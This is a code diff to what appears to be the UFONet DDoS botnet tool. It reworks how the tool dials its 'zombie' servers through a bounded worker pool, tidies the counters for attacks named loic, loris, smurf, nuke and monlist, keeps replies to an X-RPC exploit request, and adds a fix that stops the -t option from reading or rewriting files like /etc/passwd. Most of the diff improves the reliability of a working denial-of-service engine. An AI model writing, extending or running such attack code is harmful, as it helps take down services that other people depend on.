@@ -80,6 +80,18 @@ from core.mods.pipeline import PIPELINE
 
 DEBUG = False # use 'True' for detailed traceback
 
+# the mothership statistics file: 'core/json/' is gitignored, so a fresh clone
+# has no stats.json at all (every update_*_stats() used to died with
+# FileNotFoundError until update_flying_stats() happened to create it)
+MOTHERSHIP_STATS = {
+    "flying": "0", "missions": "0", "scanner": "0", "transferred": "0",
+    "max_chargo": "0", "completed": "0", "loic": "0", "loris": "0",
+    "ufosyn": "0", "spray": "0", "smurf": "0", "fraggle": "0", "xmas": "0",
+    "ufoack": "0", "uforst": "0", "droper": "0", "overlap": "0", "pinger": "0",
+    "ufoudp": "0", "nuke": "0", "tachyon": "0", "monlist": "0", "sniper": "0",
+    "crashed": "0",
+}
+
 class UFONet(object):
 
     def __init__(self):
@@ -2024,24 +2036,40 @@ class UFONet(object):
     def _ensure_dialer(self):
         """Create the attack engine's dialer for this run (once)."""
         if getattr(self, '_dialer', None) is None:
-            from .engine import ZombieDialer as _ZD, TokenBucket as _TB, FailureTracker as _FT
             workers = int(getattr(self.options, 'threads', 5) or 5)
             limiter = None
             rps = getattr(self.options, 'rps', None)
             if rps:
                 try:
-                    limiter = _TB(rate=float(rps), burst=max(1.0, float(rps) / 10.0))
+                    limiter = TokenBucket(rate=float(rps), burst=max(1.0, float(rps) / 10.0))
                 except (TypeError, ValueError):
                     limiter = None
-            self._dialer = _ZD(workers=workers, limiter=limiter,
-                               failures=_FT(threshold=3))
+            self._dialer = ZombieDialer(workers=workers, limiter=limiter,
+                                        failures=FailureTracker(threshold=3))
             self._dialer.start()
         return self._dialer
 
     def _dial_one(self, zombie):
-        """One dialer job: dial a single zombie through the herd."""
+        """One dialer job: dial a single zombie through the herd.
+
+        Kept for callers that have no flags to snapshot; the queued path
+        (_queue_zombie) is the one used by the pool.
+        """
         from .zombie import Zombie
         return Zombie(self, zombie).connect()
+
+    def _queue_zombie(self, zombie):
+        """A1: queue one zombie on the bounded pool, snapshotting its request
+        flags (head/payload/attack_mode) in THIS thread.
+
+        A pool worker picks the job up later than the caller that queued it,
+        and send_zombies()/testing() flip those flags around the submit; reading
+        them at job time would dial the wrong request (or, with all three off,
+        a request with no URL at all).
+        """
+        z = Zombie(self, zombie)
+        return self._dialer.submit(zombie, lambda _name, _z=z: _z.connect(),
+                                   on_skip=self._dial_skipped)
 
     def _dial_skipped(self, zombie):
         """A2: report a circuit-broken zombie without dialling it."""
@@ -2052,14 +2080,53 @@ class UFONet(object):
             self.num_discard_zombies = self.num_discard_zombies + 1
         self.herd.kill_zombie(zombie, [503, 0, 0], True)
 
+    def _drain_dialer(self, timeout=None):
+        """A1: wait for the queued zombies to be dialled by the bounded pool.
+
+        The thread-per-zombie callers waited on ``herd.no_more_zombies()``
+        (a ``threading.active_count()`` heuristic); a *persistent* pool keeps
+        its workers alive, so that heuristic would never fire again and the
+        caller would spin forever. The pool's own outstanding counter is the
+        deterministic signal, still capped by the same --expire timing.
+        """
+        dialer = getattr(self, '_dialer', None)
+        if timeout is None:
+            try:
+                timeout = int(self.options.expire)
+            except (TypeError, ValueError):
+                timeout = None
+            if not timeout or timeout < 1:
+                timeout = self.expire_timing
+        if dialer is None:
+            # no pool was started (nothing queued): fall back to the legacy
+            # thread heuristic, under the same bounded wait
+            deadline = time.monotonic() + timeout
+            while self.herd.no_more_zombies() == False:
+                if time.monotonic() >= deadline:
+                    break
+                time.sleep(1)
+            return
+        dialer.drain(timeout=timeout)
+
+    def _retire_dialer(self):
+        """A1: stop the bounded pool (purge/abandon/AI waits still count live
+        threads, and pool workers would keep them elevated forever)."""
+        dialer = getattr(self, '_dialer', None)
+        if dialer is not None:
+            dialer.stop()
+            self._dialer = None
+
     # starting new zombie thread
     def connect_zombies(self, zombie):
-        max_alive = (self.options.threads or 5) + 50
-        while (threading.active_count() - self.herd.living) >= max_alive:
-            time.sleep(0.05)
-        z=Zombie(self, zombie)
-        t = threading.Thread(target=z.connect, name=zombie)
-        t.start()
+        # A1: one bounded worker pool for the whole flow (was: one raw thread
+        # per zombie plus a sleep-loop throttle). This is the last
+        # thread-per-zombie caller: testing()'s HEAD and payload head-checks.
+        self._ensure_dialer()
+        try:
+            self._queue_zombie(zombie)
+        except Exception:
+            print("[Info] [Zombies] " + zombie + " -> FAILED (cannot connect!)")
+            self.total_zombies_failed_connection = self.total_zombies_failed_connection + 1 # used to manage threading pool
 
     # single connection handling
     def connect_zombie(self, zombie):
@@ -2117,292 +2184,228 @@ class UFONet(object):
         self.total_botnet = str(_total)
         return self.total_botnet
 
+    def _read_stats(self):
+        """Mothership statistics as a dict; every known key is guaranteed.
+
+        A missing 'core/json/' (fresh clone, or running from another cwd) and a
+        truncated/foreign json both used to raise out of update_*_stats() and
+        kill the run: fall back to a zeroed skeleton (written back when we can)
+        instead. Values already in the file always win.
+        """
+        combined = dict(MOTHERSHIP_STATS)
+        try:
+            with open(self.mothership_stats_file, "r") as stats_json_file:
+                loaded = json.load(stats_json_file)
+            if isinstance(loaded, dict):
+                combined.update(loaded)
+                return combined
+        except (OSError, ValueError, TypeError):
+            pass
+        directory = os.path.dirname(self.mothership_stats_file)
+        try:
+            if directory:
+                os.makedirs(directory, exist_ok=True)
+            with open(self.mothership_stats_file, "w") as stats_json_file:
+                json.dump(combined, stats_json_file, indent=4)
+        except OSError:
+            pass
+        return combined
+
+    def _write_stats(self, data):
+        """Persist the statistics dict (best effort: stats are not the attack)."""
+        try:
+            with open(self.mothership_stats_file, "w") as stats_json_file:
+                stats_json_file.write(json.dumps(data))
+        except OSError:
+            pass
+
     def update_flying_stats(self):
-        if not os.path.exists(self.mothership_stats_file) == True: # create data when no stats file (first time used)
-            with open(self.mothership_stats_file, "w") as f:
-                json.dump({"flying": "0", "missions": "0", "scanner": "0", "transferred": "0", "max_chargo": "0", "completed": "0", "loic": "0", "loris": "0", "ufosyn": "0", "spray": "0", "smurf": "0", "fraggle": "0", "xmas": "0", "ufoack": "0", "uforst": "0", "droper": "0", "overlap": "0", "pinger": "0", "ufoudp": "0", "nuke": "0", "tachyon": "0", "monlist": "0", "sniper": "0", "crashed": "0"}, f, indent=4) # starting reset
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aflying = data["flying"]
         aflying = str(int(aflying) + 1) # add new flying time
         data["flying"] = aflying
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_mothership_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         acompleted = data["completed"]
         acompleted = str(int(acompleted) + 1) # add new completed attack
         data["completed"] = acompleted
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_targets_crashed(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         tcrashed = data["crashed"]
         tcrashed = str(int(tcrashed) + 1) # add new crashed target
         data["crashed"] = tcrashed
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_missions_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         missions = data["missions"]
         missions = str(int(missions) + 1) # add new mission target
         data["missions"] = missions
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_scanner_stats(self, num):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         scanner = data["scanner"]
         scanner = str(int(scanner) + int(num)) # add new zombies found by dorking to mothership stats
         data["scanner"] = scanner
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_transferred_stats(self, num):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         transferred = data["transferred"]
         transferred = str(int(transferred) + int(num)) # add new zombies found by downloading via blackholes to mothership stats
         data["transferred"] = transferred
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_max_chargo(self, chargo):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         amax_chargo = data["max_chargo"]
         if int(chargo) > int(amax_chargo): # new max chargo found
             amax_chargo = chargo # add new max chargo
         else:
             amax_chargo = data["max_chargo"]
         data["max_chargo"] = amax_chargo
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_loic_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aloic = data["loic"]
         aloic = str(int(aloic) + 1) # add new loic attack to recorded stats
         self.total_loic = self.total_loic + 1 # add new loic attack to session stats
         data["loic"] = aloic
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_loris_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aloris = data["loris"]
         aloris = str(int(aloris) + 1) # add new loris attack to recorded stats
         self.total_loris = self.total_loris + 1 # add new loris attack to session stats
         data["loris"] = aloris
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_ufosyn_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aufosyn = data["ufosyn"]
         aufosyn = str(int(aufosyn) + 1) # add new ufosyn attack to recorded stats
         self.total_syn = self.total_syn + 1 # add new ufosyn attack to session stats
         data["ufosyn"] = aufosyn
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_spray_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aspray = data["spray"]
         aspray = str(int(aspray) + 1) # add new spray attack to recorded stats
         self.total_spray = self.total_spray + 1 # add new spray attack to session stats
         data["spray"] = aspray
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_smurf_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         asmurf = data["smurf"]
         asmurf = str(int(asmurf) + 1) # add new smurf attack to recorded stats
         self.total_smurf = self.total_smurf + 1 # add new smurf attack to session stats
         data["smurf"] = asmurf
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_fraggle_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         afraggle = data["fraggle"]
         afraggle = str(int(afraggle) + 1) # add new fraggle attack to recorded stats
         self.total_fraggle = self.total_fraggle + 1 # add new fraggle attack to session stats
         data["fraggle"] = afraggle
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_xmas_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         axmas = data["xmas"]
         axmas = str(int(axmas) + 1) # add new xmas attack to recorded stats
         self.total_xmas = self.total_xmas + 1 # add new xmas attack to session stats
         data["xmas"] = axmas
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_ufoack_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aufoack = data["ufoack"]
         aufoack = str(int(aufoack) + 1) # add new ufoack attack to recorded stats
         self.total_ufoack = self.total_ufoack + 1 # add new ufoack attack to session stats
         data["ufoack"] = aufoack
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_uforst_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         auforst = data["uforst"]
         auforst = str(int(auforst) + 1) # add new uforst attack to recorded stats
         self.total_uforst = self.total_uforst + 1 # add new uforst attack to session stats
         data["uforst"] = auforst
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_droper_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         adroper = data["droper"]
         adroper = str(int(adroper) + 1) # add new droper attack to recorded stats
         self.total_droper = self.total_droper + 1 # add new droper attack to session stats
         data["droper"] = adroper
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_overlap_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aoverlap = data["overlap"]
         aoverlap = str(int(aoverlap) + 1) # add new overlap attack to recorded stats
         self.total_overlap = self.total_overlap + 1 # add new overlap attack to session stats
         data["overlap"] = aoverlap
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_pinger_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         apinger = data["pinger"]
         apinger = str(int(apinger) + 1) # add new pinger attack to recorded stats
         self.total_pinger = self.total_pinger + 1 # add new pinger attack to session stats
         data["pinger"] = apinger
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_ufoudp_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         aufoudp = data["ufoudp"]
         aufoudp = str(int(aufoudp) + 1) # add new ufoudp attack to recorded stats
         self.total_ufoudp = self.total_ufoudp + 1 # add new ufoudp attack to session stats
         data["ufoudp"] = aufoudp
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_nuke_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         anuke = data["nuke"]
         anuke = str(int(anuke) + 1) # add new nuke attack to recorded stats
         self.total_nuke = self.total_nuke + 1 # add new nuke attack to session stats
         data["nuke"] = anuke
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_tachyon_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         atachyon = data["tachyon"]
         atachyon = str(int(atachyon) + 1) # add new tachyon attack to recorded stats
         self.total_tachyon = self.total_tachyon + 1 # add new tachyon attack to session stats
         data["tachyon"] = atachyon
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_monlist_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         amonlist = data["monlist"]
         amonlist = str(int(amonlist) + 1) # add new monlist attack to recorded stats
         self.total_monlist = self.total_monlist + 1 # add new monlist attack to session stats
         data["monlist"] = amonlist
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def update_sniper_stats(self):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+        data = self._read_stats()
         asniper = data["sniper"]
         asniper = str(int(asniper) + 1) # add new sniper attack to recorded stats
         self.total_sniper = self.total_sniper + 1 # add new sniper attack to session stats
         data["sniper"] = asniper
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
+        self._write_stats(data)
 
     def uploading_list(self):
         from io import BytesIO
@@ -4799,7 +4802,7 @@ class UFONet(object):
                     print("[Info] [Zombies] Sniping: " + options.target)
                 # A1: one bounded pool for the whole run (was: one raw thread
                 # per zombie per round + a sleep-loop throttle)
-                self._dialer.submit(zombie, self._dial_one, on_skip=self._dial_skipped)
+                self._queue_zombie(zombie)
                 if self.options.dbstress: # try to stress db on target by using vulnerable Open Redirect web servers
                     self.db_flash = self.db_flash + 1
                     stress = self.stressing(target, zombie)
@@ -5086,7 +5089,7 @@ class UFONet(object):
                     if rpc_timeout < 1:
                         rpc_timeout = 5 
                     req = urllib.request.Request(rpc, rpc_exploit.encode('utf-8'), headers)
-                    urllib.request.urlopen(req, context=self.ctx, timeout=rpc_timeout)
+                    target_reply = urllib.request.urlopen(req, context=self.ctx, timeout=rpc_timeout).read() # was: discarded, but --verbose printed it (NameError)
                     self.rpcs_hit = self.rpcs_hit + 1 # add rpc hit to stats
                     if self.options.verbose:
                         print("[Info] [X-RPCs] Reply:", target_reply)
@@ -5179,7 +5182,7 @@ class UFONet(object):
     def extract_zombies(self):
         # extract zombies from file [I/O delegated to core.roster; same messages]
         options = self.options
-        path = options.test or self.zombies_file
+        path = self._botnet_list_path(options.test) if options.test else self.zombies_file
         if options.test and not self._is_botnet_list(options.test):
             print("\n[Error] [AI] [Control] -t only accepts botnet/*.txt files -> [Aborting!]\n")
             return
@@ -5204,18 +5207,36 @@ class UFONet(object):
             return
         return zombies
 
+    def _botnet_list_path(self, path):
+        """Normalize a -t value to the path it names inside botnet/.
+
+        H4 made -t refuse anything that was not a bare basename, which also
+        refused its own documented form ('botnet/zombies.txt') and left the
+        bare form resolving against the *current* directory (i.e. only working
+        with cwd=botnet/). Both forms name a botnet/ file; anything else
+        (absolute paths, '..', other directories) is still refused.
+        """
+        name = os.path.basename(str(path).replace('\\', '/'))
+        return os.path.join('botnet', name)
+
     def _is_botnet_list(self, path):
-        """True when *path* is one of our own botnet/*.txt files.
+        """True when *path* names one of our own botnet/*.txt files.
 
         H4: -t/--test-all used to accept any path and later REWROTE it, so
-        '-t /etc/passwd' both read and replaced arbitrary files. A bare
-        basename inside botnet/ is the only accepted form now.
+        '-t /etc/passwd' both read and replaced arbitrary files. Both the
+        documented 'botnet/name.txt' and the bare 'name.txt' are accepted now
+        (the bare form was the only one left by H4, and it resolved against the
+        current directory, so the flag only worked from inside botnet/).
+
+        This is only a sanity filter: the *containment* comes from
+        _botnet_list_path(), which forces the botnet/ prefix.
         """
-        if not isinstance(path, str) or path != os.path.basename(path):
+        if not isinstance(path, str):
             return False
-        if path.startswith('.') or '/' in path or '\\' in path:
+        name = os.path.basename(str(path).replace('\\', '/'))
+        if not name or name.startswith('.'):
             return False
-        return path.lower().endswith('.txt')
+        return name.lower().endswith('.txt')
 
     def extract_target_list(self):
         options = self.options
@@ -5253,8 +5274,9 @@ class UFONet(object):
             if not self._is_botnet_list(options.test):  # H4: never rewrite an operator path
                 print("[Error] [AI] [Zombies] Refusing to write '" + str(options.test) + "' (not a botnet/*.txt file)\n")
                 return
-            if _roster.write_entries(options.test, zombies_ready) < 0:
-                print("[Error] [AI] [Zombies] Could not re-write: '" + str(options.test) + "' -> [Aborting!]\n")
+            _test_path = self._botnet_list_path(options.test)
+            if _roster.write_entries(_test_path, zombies_ready) < 0:
+                print("[Error] [AI] [Zombies] Could not re-write: '" + str(_test_path) + "' -> [Aborting!]\n")
         if options.search or options.dorks or options.autosearch or options.download or options.download_nodes: # append only new zombies to list (dorking supported)
             _new_n, _new = _roster.append_entries(self.zombies_file, zombies_ready)
             if _new_n > 0:
@@ -5722,8 +5744,7 @@ class UFONet(object):
                     self.connect_zombies(zombie)
                 except:
                     pass
-        while self.herd.no_more_zombies() == False:
-            time.sleep(1)
+        self._drain_dialer() # A1: bounded pool, same --expire timing as before
         for zombie in self.herd.done:
             zombie = str(zombie)
             t = urlparse(zombie)
@@ -5794,8 +5815,8 @@ class UFONet(object):
                 except:
                     pass
                 self.payload = False
-            while self.herd.no_more_zombies() == False:
-                time.sleep(1)
+            self._drain_dialer() # A1: bounded pool, same --expire timing as before
+            self._retire_dialer() # A1: nothing is queued after the head-checks
             for zombie in self.herd.done:
                 zombie = str(zombie)
                 t = urlparse(zombie)
@@ -6183,7 +6204,8 @@ class UFONet(object):
         self.doll.join()
         self.herd.list_fails()
 
-    def check_target_status(self):
+    def check_target_status(self, target=None):
+        target = target if target is not None else getattr(self.options, 'target', None)
         if self.num_is_down > 0 and self.num_is_up == 0: # check for: 1 or more down, 0 up
             print("\n[Info] [AI] Congratulations!! -> [Target looks OFFLINE!]\n")
             if not self.options.forceyes:
@@ -6444,7 +6466,7 @@ class UFONet(object):
                                 print("\n" + '='*42)
                                 print("\n[Info] [AI] [Control] All [Zombies] have returned for this round! -> [Refolding!]")
                     if not self.options.attackme and not self.options.disableucavs: # check for target's status returned by [UCAVs]
-                        self.check_target_status()
+                        self.check_target_status(target)
                     if not self.options.attackme and not self.options.disablepurge: # enable [Zombies] purge round check
                         if getattr(self, '_dialer', None) is not None:
                             # retire the pool for this round: the purge/abandon
